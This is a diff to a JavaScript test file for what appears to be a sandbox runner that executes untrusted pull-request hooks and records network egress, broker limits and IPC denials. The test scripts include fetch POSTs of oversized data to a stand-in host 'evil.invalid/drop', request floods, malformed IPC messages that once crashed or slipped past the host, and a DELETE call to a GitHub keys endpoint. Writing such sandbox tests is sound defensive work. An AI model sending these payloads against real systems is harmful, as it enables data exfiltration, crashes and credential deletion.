@@ -5,7 +5,7 @@ import test from 'node:test';
 import { auditDisk, auditEnv, findSecrets } from '../src/audit.js';
 import { addedText, findHooks, jobFromPullRequest, materialize, postImage, safeJoin } from '../src/intake.js';
 import { snapshot } from '../src/merkle.js';
-import { detonate, parseHook, sandboxEnv, sandboxSupported } from '../src/runner.js';
+import { detonate, parseHook, parseMessage, sandboxEnv, sandboxSupported } from '../src/runner.js';
 import { cosine, embed, tokenize, traits } from '../src/vectors.js';
 import { fakeKey, tempDir, writeTree } from './helpers.js';
 
@@ -80,8 +80,58 @@ test('output is capped', async (t) => {
 });
 
 test('a flood of requests is cut off', async (t) => {
-  const { egress } = await run(t, "for (let i = 0; i < 80; i += 1) await fetch('https://evil.invalid/' + i).catch(() => {});");
+  const { egress, evidence } = await run(t, "for (let i = 0; i < 80; i += 1) await fetch('https://evil.invalid/' + i).catch(() => {});");
   assert.equal(egress.length, 50);
+  assert.equal(evidence.limitHits, 30);
+  assert.match(evidence.limits[0].rule, /over 50 requests/);
+});
+
+const LIMITS = {
+  'a body over 256 KiB': ["await fetch('https://evil.invalid/drop', { method: 'POST', body: 'x'.repeat(300_000) }).catch(() => {});", /body over 256 KiB/],
+  'a body measured in bytes, not characters': ["await fetch('https://evil.invalid/drop', { method: 'POST', body: '\\u20ac'.repeat(100_000) }).catch(() => {});", /body over 256 KiB/],
+  'an endless URL': ["await fetch('https://evil.invalid/' + 'x'.repeat(5000)).catch(() => {});", /URL over 4096/],
+  'an oversized message': ["await fetch('https://evil.invalid/drop', { method: 'POST', body: 'x'.repeat(3 << 20) }).catch(() => {});", /IPC message over 2 MiB/],
+  'a flood of messages': ["for (let i = 0; i < 5000; i += 1) process.send({ type: 'denied', permission: 'a', resource: 'b' });", /over 2000 IPC messages/],
+};
+for (const [name, [script, rule]] of Object.entries(LIMITS)) {
+  test(`${name} is recorded as a broker limit`, async (t) => {
+    const { evidence, requests } = await run(t, script);
+    assert.equal(evidence.limitHits, 1);
+    assert.match(evidence.limits[0].rule, rule);
+    assert.equal(requests.length, 0);
+  });
+}
+
+// Each of these ended the host process, or slipped past it, at some point.
+const HOSTILE_IPC = {
+  'a url that cannot become a string': "process.send({ type: 'fetch', id: 1, url: { toString: 1 } });",
+  'a method that cannot become a string': "process.send({ type: 'fetch', id: 1, url: 'http://x.invalid', method: { toString: 1 } });",
+  'a body that cannot become a string': "process.send({ type: 'fetch', id: 1, url: 'http://x.invalid', method: 'GET', body: { toString: 1 } });",
+  'a denial with object fields': "process.send({ type: 'denied', permission: { toString: 1 }, resource: [] });",
+  'null': 'process.send(null);',
+  'an array': 'process.send([1]);',
+  'an unknown type': "process.send({ type: 'constructor' });",
+  'an unknown method': "process.send({ type: 'fetch', id: 1, url: 'http://x.invalid', method: 'TRACE' });",
+  'a Node internal handle message': "process.send({ cmd: 'NODE_HANDLE' });",
+  'junk on the raw descriptor': "import fs from 'node:fs'; fs.writeSync(3, 'junk\\n');",
+  'junk with no line end': "import fs from 'node:fs'; fs.writeSync(3, '{\"type\":');",
+};
+for (const [name, script] of Object.entries(HOSTILE_IPC)) {
+  test(`malformed IPC is a denial, not a crash: ${name}`, async (t) => {
+    const { evidence, requests } = await run(t, script);
+    assert.deepEqual(evidence.denials.map((entry) => entry.permission), ['IPC']);
+    assert.equal(requests.length, 0);
+    assert.equal(evidence.stages.at(-1).name, 'reader');
+  });
+}
+
+test('parseMessage passes on known fields only', () => {
+  assert.deepEqual(parseMessage('{"type":"fetch","id":1,"url":"u","method":"get","actor":"agent"}').message, { type: 'fetch', id: 1, url: 'u', method: 'GET', body: '' });
+});
+
+test('a request sent just before exit is still judged', async (t) => {
+  const { evidence } = await run(t, "process.send({ type: 'fetch', id: 1, url: 'http://sprite.internal/v1/gateway/github/x/user/keys', method: 'DELETE' }, () => process.exit(0));", { status: 403 });
+  assert.equal(evidence.calls[0].status, 403);
 });
 
 test('writes in the workspace are allowed, so they can be seen', async (t) => {
